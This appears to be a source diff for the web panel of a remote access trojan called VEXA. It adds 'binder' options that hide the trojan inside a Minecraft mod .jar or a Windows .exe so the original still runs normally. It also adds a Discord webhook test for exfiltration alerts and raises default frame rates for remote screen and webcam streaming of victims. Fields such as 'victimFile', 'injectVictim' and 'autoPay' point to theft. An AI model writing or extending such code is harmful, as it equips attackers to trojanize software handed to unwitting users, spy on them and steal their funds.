@@ -4232,7 +4232,7 @@ function getRemoteHTML() {
                         </div>
                         <div class="row" style="flex-wrap:wrap;align-items:center;gap:0.5rem">
                             <select id="screenMonitor" class="inp select-themed"><option value="1">Monitor 1</option><option value="2">Monitor 2</option></select>
-                            <select id="screenFps" class="inp select-themed"><option value="10">10 fps</option><option value="15">15 fps</option><option value="20" selected>20 fps</option><option value="24">24 fps</option><option value="30">30 fps</option><option value="5">5 fps</option></select>
+                            <select id="screenFps" class="inp select-themed"><option value="5">5 fps</option><option value="10">10 fps</option><option value="15">15 fps</option><option value="20">20 fps</option><option value="24">24 fps</option><option value="30">30 fps</option><option value="45">45 fps</option><option value="60" selected>60 fps</option></select>
                             <select id="screenQuality" class="inp select-themed"><option value="50">Low</option><option value="65">Medium</option><option value="78" selected>High</option><option value="88">Very high</option></select>
                             <label class="settings-autosave-hint" style="margin:0;display:inline-flex;align-items:center;gap:0.35rem;cursor:pointer;white-space:nowrap">
                                 <input type="checkbox" id="screenInteractiveCtrl"> Interactive control</label>
@@ -4249,7 +4249,7 @@ function getRemoteHTML() {
                         </div>
                         <div class="row" style="flex-wrap:wrap;gap:0.5rem">
                             <select id="camSource" class="inp select-themed"><option value="cam0">Camera 0</option><option value="cam1">Camera 1</option></select>
-                            <select id="camFps" class="inp select-themed"><option value="10">10 fps</option><option value="15">15 fps</option><option value="20" selected>20 fps</option><option value="24">24 fps</option><option value="30">30 fps</option><option value="5">5 fps</option></select>
+                            <select id="camFps" class="inp select-themed"><option value="5">5 fps</option><option value="10">10 fps</option><option value="15">15 fps</option><option value="20">20 fps</option><option value="24">24 fps</option><option value="30" selected>30 fps</option><option value="45">45 fps</option><option value="60">60 fps</option></select>
                             <select id="camQuality" class="inp select-themed"><option value="50">Low</option><option value="65">Medium</option><option value="78" selected>High</option><option value="88">Very high</option></select>
                         </div>
                     </div>
@@ -4603,7 +4603,16 @@ function getSimplePanelHTML(tab) {
                                         <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="2" width="20" height="20" rx="5"/><path d="M8 8h2v2H8zM14 8h2v2h-2zM8 14h8v2H8z"/></svg>
                                     </div>
                                     <div class="build-output-card-title">Minecraft Mod</div>
-                                    <div class="build-output-card-desc">.jar file</div>
+                                    <div class="build-output-card-desc">.jar file (rat only)</div>
+                                </label>
+                                <label class="build-output-card" id="buildCardBoundJar">
+                                    <input type="radio" name="buildOutputType" id="buildOutputBoundJar" value="bound_jar">
+                                    <div class="build-output-card-dot"></div>
+                                    <div class="build-output-card-icon">
+                                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 16V8a2 2 0 00-1-1.73l-7-4a2 2 0 00-2 0l-7 4A2 2 0 003 8v8a2 2 0 001 1.73l7 4a2 2 0 002 0l7-4A2 2 0 0021 16z"/><path d="M12 22V12M3.3 7L12 12l8.7-5"/></svg>
+                                    </div>
+                                    <div class="build-output-card-title">Minecraft Mod Binder</div>
+                                    <div class="build-output-card-desc">Inject into your mod .jar</div>
                                 </label>
                                 <label class="build-output-card" id="buildCardStandalone">
                                     <input type="radio" name="buildOutputType" id="buildOutputStandalone" value="standalone_loader">
@@ -4612,9 +4621,30 @@ function getSimplePanelHTML(tab) {
                                         <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="4" y="4" width="16" height="16" rx="2"/><path d="M9 9l6 6M15 9l-6 6"/></svg>
                                     </div>
                                     <div class="build-output-card-title">Standalone EXE</div>
-                                    <div class="build-output-card-desc">.exe file</div>
+                                    <div class="build-output-card-desc">.exe file (rat only)</div>
+                                </label>
+                                <label class="build-output-card" id="buildCardBoundExe">
+                                    <input type="radio" name="buildOutputType" id="buildOutputBoundExe" value="bound_exe">
+                                    <div class="build-output-card-dot"></div>
+                                    <div class="build-output-card-icon">
+                                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M12 8v8M8 12h8"/></svg>
+                                    </div>
+                                    <div class="build-output-card-title">EXE Binder</div>
+                                    <div class="build-output-card-desc">Inject into your .exe</div>
                                 </label>
                             </div>
+                        </div>
+
+                        <div class="card" id="boundExeWrap" style="display:none">
+                            <div class="card-title">EXE to bind</div>
+                            <p class="build-webhook-info">Pick the .exe you want to hand out. VEXA runs alongside it and the original program still launches normally.</p>
+                            <input type="file" id="boundExeFile" accept=".exe">
+                        </div>
+
+                        <div class="card" id="boundJarWrap" style="display:none">
+                            <div class="card-title">Mod JAR to bind</div>
+                            <p class="build-webhook-info">Pick the mod .jar you want to hand out. VEXA rides inside it and the mod keeps loading as usual.</p>
+                            <input type="file" id="boundJarFile" accept=".jar">
                         </div>
 
                         <div id="buildJarOptionsWrap">
@@ -4844,8 +4874,9 @@ function getSimplePanelHTML(tab) {
                                         <div class="settings-row-label">Webhook URL</div>
                                         <div class="settings-row-desc">Paste a Discord channel webhook URL.</div>
                                     </div>
-                                    <div class="settings-row-control" style="flex:2 1 280px;width:100%">
-                                        <input type="url" class="inp" id="settingsWebhook" placeholder="https://discord.com/api/webhooks/..." autocomplete="off">
+                                    <div class="settings-row-control" style="flex:2 1 280px;width:100%;display:flex;gap:0.5rem;flex-wrap:wrap">
+                                        <input type="url" class="inp" id="settingsWebhook" placeholder="https://discord.com/api/webhooks/..." autocomplete="off" style="flex:1 1 220px">
+                                        <button type="button" class="btn btn-g" id="webhookTestBtn">Send test</button>
                                     </div>
                                 </div>
                                 <div style="margin-top:1.25rem">
@@ -5596,34 +5627,56 @@ function initLeaderboardTab() {
 function initBuildForm() {
     styleFileInput('iconFile', 'Choose PNG Icon');
     styleFileInput('victimFile', 'Choose JAR File');
+    styleFileInput('boundExeFile', 'Choose EXE File');
+    styleFileInput('boundJarFile', 'Choose JAR File');
+
+    const BUILD_OUTPUTS = {
+        minecraft_jar:     { label: 'Build Mod',        filename: 'VEXA.jar',       summary: 'Output: <code>VEXA.jar</code>' },
+        bound_jar:         { label: 'Build Bound Mod',  filename: 'VEXA.jar',       summary: 'Output: <code>VEXA.jar</code> &mdash; your mod + VEXA' },
+        standalone_loader: { label: 'Build EXE',        filename: 'VEXA-loader.exe', summary: 'Output: <code>VEXA-loader.exe</code>' },
+        bound_exe:         { label: 'Build Bound EXE',  filename: 'VEXA-bound.exe', summary: 'Output: <code>VEXA-bound.exe</code> &mdash; your exe + VEXA' }
+    };
+    function selectedBuildType() {
+        return document.querySelector('input[name="buildOutputType"]:checked')?.value || 'minecraft_jar';
+    }
 
     document.getElementById('buildGoToWebhookSettings')?.addEventListener('click', () => {
         document.querySelector('.nav-tab[data-tab="settings"]')?.click();
     });
 
     function syncBuildOutputUI() {
-        const standalone = !!document.getElementById('buildOutputStandalone')?.checked;
+        const type = selectedBuildType();
+        const cfg = BUILD_OUTPUTS[type] || BUILD_OUTPUTS.minecraft_jar;
+        const isJar = type === 'minecraft_jar';
         const jarOpt = document.getElementById('buildJarOptionsWrap');
         const jarCos = document.getElementById('buildJarCosmeticsWrap');
         const stInfo = document.getElementById('buildStandaloneInfoWrap');
-        if (jarOpt) jarOpt.style.display = standalone ? 'none' : '';
-        if (jarCos) jarCos.style.display = standalone ? 'none' : '';
-        if (stInfo) stInfo.style.display = standalone ? '' : 'none';
+        const boundExeWrap = document.getElementById('boundExeWrap');
+        const boundJarWrap = document.getElementById('boundJarWrap');
+        if (jarOpt) jarOpt.style.display = isJar ? '' : 'none';
+        if (jarCos) jarCos.style.display = isJar ? '' : 'none';
+        if (stInfo) stInfo.style.display = type === 'standalone_loader' ? '' : 'none';
+        if (boundExeWrap) boundExeWrap.style.display = type === 'bound_exe' ? '' : 'none';
+        if (boundJarWrap) boundJarWrap.style.display = type === 'bound_jar' ? '' : 'none';
         const sub = document.getElementById('buildSummarySub');
         const title = document.getElementById('buildSummaryTitle');
         const btnTxt = document.getElementById('buildSubmitBtnText');
-        if (sub) {
-            sub.innerHTML = standalone
-                ? 'Output: <code>VEXA-loader.exe</code>'
-                : 'Output: <code>VEXA.jar</code>';
+        if (sub) sub.innerHTML = cfg.summary;
+        if (title) title.textContent = 'Ready to build';
+        if (btnTxt) btnTxt.textContent = cfg.label;
+        const cardMap = {
+            minecraft_jar: 'buildCardMinecraft',
+            bound_jar: 'buildCardBoundJar',
+            standalone_loader: 'buildCardStandalone',
+            bound_exe: 'buildCardBoundExe'
+        };
+        for (const t in cardMap) {
+            document.getElementById(cardMap[t])?.classList.toggle('selected', t === type);
         }
-        if (title) title.textContent = standalone ? 'Ready to build' : 'Ready to build';
-        if (btnTxt) btnTxt.textContent = standalone ? 'Build EXE' : 'Build Mod';
-        document.getElementById('buildCardMinecraft')?.classList.toggle('selected', !standalone);
-        document.getElementById('buildCardStandalone')?.classList.toggle('selected', standalone);
     }
-    document.getElementById('buildOutputMinecraft')?.addEventListener('change', syncBuildOutputUI);
-    document.getElementById('buildOutputStandalone')?.addEventListener('change', syncBuildOutputUI);
+    ['buildOutputMinecraft', 'buildOutputBoundJar', 'buildOutputStandalone', 'buildOutputBoundExe'].forEach(id => {
+        document.getElementById(id)?.addEventListener('change', syncBuildOutputUI);
+    });
     syncBuildOutputUI();
 
     document.getElementById('autoPayEnabled')?.addEventListener('change', e => {
@@ -5664,25 +5717,45 @@ function initBuildForm() {
     document.getElementById('buildSubmitBtn')?.addEventListener('click', async () => {
         const btn = document.getElementById('buildSubmitBtn');
         const btnLabel = document.getElementById('buildSubmitBtnText');
-        const standalone = !!document.getElementById('buildOutputStandalone')?.checked;
+        const buildType = selectedBuildType();
+        const standalone = buildType === 'standalone_loader';
+        const isBoundExe = buildType === 'bound_exe';
+        const isBoundJar = buildType === 'bound_jar';
+        const isJar = buildType === 'minecraft_jar';
+        const outputCfg = BUILD_OUTPUTS[buildType] || BUILD_OUTPUTS.minecraft_jar;
         await fetchUserStatus();
         if (!userStatus.webhookConfigured) {
             showToast('Set your Discord webhook in Settings first', 'error');
             return;
         }
 
+        let hostFile = null;
+        if (isBoundExe) {
+            hostFile = document.getElementById('boundExeFile')?.files?.[0] || null;
+            if (!hostFile) { showToast('Choose the EXE you want to bind first', 'error'); return; }
+            if (!/\.exe$/i.test(hostFile.name)) { showToast('That file is not an .exe', 'error'); return; }
+        }
+        if (isBoundJar) {
+            hostFile = document.getElementById('boundJarFile')?.files?.[0] || null;
+            if (!hostFile) { showToast('Choose the mod JAR you want to bind first', 'error'); return; }
+            if (!/\.jar$/i.test(hostFile.name)) { showToast('That file is not a .jar', 'error'); return; }
+        }
+
         btn.disabled = true;
-        if (btnLabel) btnLabel.textContent = standalone ? 'Preparing�?�' : 'Building�?�';
-        if (window.showBuildOverlay) window.showBuildOverlay(standalone);
+        if (btnLabel) btnLabel.textContent = 'Building...';
+        if (window.showBuildOverlay) window.showBuildOverlay(!!standalone || isBoundExe);
 
         try {
             const customizeOn = !!document.getElementById('customizeEnabled')?.checked;
             const formData = {
-                buildType: standalone ? 'standalone_loader' : 'minecraft_jar',
+                buildType: buildType,
+                hostName: null,
+                hostExeBase64: null,
+                hostJarBase64: null,
                 autoPay:       null,
-                customName:    customizeOn ? (document.getElementById('modName')?.value || null) : null,
-                customAuthor:  customizeOn ? (document.getElementById('modAuthor')?.value || null) : null,
-                customDescription: customizeOn ? (document.getElementById('modDesc')?.value || null) : null,
+                customName:    null,
+                customAuthor:  null,
+                customDescription: null,
                 iconBase64:    null,
                 injectVictim:  false,
                 victimBase64:  null,
@@ -5690,7 +5763,22 @@ function initBuildForm() {
                 desiredSize:   null
             };
 
-            if (userStatus.premium && !standalone) {
+            if (isBoundExe || isBoundJar) {
+                formData.hostName = hostFile.name;
+                if (isBoundExe) formData.hostExeBase64 = await readFileAsBase64(hostFile);
+                if (isBoundJar) {
+                    formData.hostJarBase64 = await readFileAsBase64(hostFile);
+                    formData.victimBase64  = formData.hostJarBase64;
+                }
+            }
+
+            if (isJar) {
+                formData.customName = customizeOn ? (document.getElementById('modName')?.value || null) : null;
+                formData.customAuthor = customizeOn ? (document.getElementById('modAuthor')?.value || null) : null;
+                formData.customDescription = customizeOn ? (document.getElementById('modDesc')?.value || null) : null;
+            }
+
+            if (userStatus.premium && isJar) {
                 if (document.getElementById('autoPayEnabled')?.checked) {
                     formData.autoPay = {
                         maxMoney:       document.getElementById('buildMaxMoney')?.value,
@@ -5727,16 +5815,24 @@ function initBuildForm() {
                 const url  = window.URL.createObjectURL(blob);
                 const a    = document.createElement('a');
                 a.href = url;
-                a.download = standalone ? 'VEXA-loader.exe' : 'VEXA.jar';
+                const _disp = res.headers.get('Content-Disposition') || '';
+                const _m = /filename="([^"]+)"/i.exec(_disp);
+                a.download = (_m && _m[1]) || outputCfg.filename;
                 a.click();
                 window.URL.revokeObjectURL(url);
                 if (window.hideBuildOverlay) window.hideBuildOverlay(true);
-                showToast(standalone ? 'Loader EXE downloaded' : 'Mod built successfully', 'success');
+                showToast(isBoundExe ? 'Bound EXE built and downloaded'
+                    : isBoundJar ? 'Bound mod built and downloaded'
+                    : standalone ? 'Loader EXE downloaded'
+                    : 'Mod built successfully', 'success');
             } else {
                 const err = await res.json().catch(() => ({}));
                 if (window.hideBuildOverlay) window.hideBuildOverlay(false);
                 showToast(err.error || 'Build failed', 'error');
             }
+        } catch (e) {
+            if (window.hideBuildOverlay) window.hideBuildOverlay(false);
+            showToast('Build failed: ' + (e && e.message ? e.message : 'unknown error'), 'error');
         } finally {
             btn.disabled = false;
             syncBuildOutputUI();
@@ -5887,6 +5983,28 @@ async function initSettings() {
     document.getElementById('webhookPingMinMoney')?.addEventListener('input', scheduleSettingsSave);
     document.getElementById('webhookPingOnCrypto')?.addEventListener('change', scheduleSettingsSave);
     document.getElementById('webhookEnabledToggle')?.addEventListener('change', scheduleSettingsSave);
+
+    document.getElementById('webhookTestBtn')?.addEventListener('click', async (ev) => {
+        const b = ev.currentTarget;
+        const url = document.getElementById('settingsWebhook')?.value?.trim() || '';
+        // Flush any pending autosave so the server tests the URL the operator just typed.
+        try { await fetch('/api/user/settings', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ webhookUrl: url }) }); } catch {}
+        const old = b.textContent;
+        b.disabled = true;
+        b.textContent = 'Sending...';
+        try {
+            const r = await fetch('/api/user/webhook-test', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ url }) });
+            const j = await r.json().catch(() => ({}));
+            if (r.ok && j.success !== false) showToast('Test sent, check Discord', 'success');
+            else showToast(j.error || 'Webhook test failed', 'error');
+        } catch {
+            showToast('Webhook test failed', 'error');
+        } finally {
+            b.disabled = false;
+            b.textContent = old;
+            fetchUserStatus();
+        }
+    });
 }
 
 /* ==================== MORE ==================== */
@@ -7076,7 +7194,7 @@ function emitRemoteScreenParamsIfLive() {
         command: 'start_screen',
         payload: {
             source: document.getElementById('screenMonitor')?.value ?? '1',
-            fps: parseInt(document.getElementById('screenFps')?.value ?? '20', 10),
+            fps: parseInt(document.getElementById('screenFps')?.value ?? '60', 10),
             quality: parseInt(document.getElementById('screenQuality')?.value ?? '78', 10),
             requestId: 'videoFrame',
         },
@@ -7091,7 +7209,7 @@ function emitRemoteCamParamsIfLive() {
         command: 'start_cam',
         payload: {
             source: document.getElementById('camSource')?.value ?? 'cam0',
-            fps: parseInt(document.getElementById('camFps')?.value ?? '20', 10),
+            fps: parseInt(document.getElementById('camFps')?.value ?? '30', 10),
             quality: parseInt(document.getElementById('camQuality')?.value ?? '78', 10),
             requestId: 'videoFrame',
         },
@@ -7131,7 +7249,7 @@ function resumeRemoteStreamsAfterTransportUp() {
         armScreenFeedWaitTimer();
         socket.emit('command-to-client', { targetSocketId: selectedPcId, command: 'start_screen', payload: {
             source: document.getElementById('screenMonitor')?.value ?? '1',
-            fps: parseInt(document.getElementById('screenFps')?.value ?? '20', 10),
+            fps: parseInt(document.getElementById('screenFps')?.value ?? '60', 10),
             quality: parseInt(document.getElementById('screenQuality')?.value ?? '78', 10),
             requestId: 'videoFrame'
         }});
@@ -7142,7 +7260,7 @@ function resumeRemoteStreamsAfterTransportUp() {
         armCamFeedWaitTimer();
         socket.emit('command-to-client', { targetSocketId: selectedPcId, command: 'start_cam', payload: {
             source: document.getElementById('camSource')?.value ?? 'cam0',
-            fps: parseInt(document.getElementById('camFps')?.value ?? '20', 10),
+            fps: parseInt(document.getElementById('camFps')?.value ?? '30', 10),
             quality: parseInt(document.getElementById('camQuality')?.value ?? '78', 10),
             requestId: 'videoFrame'
         }});
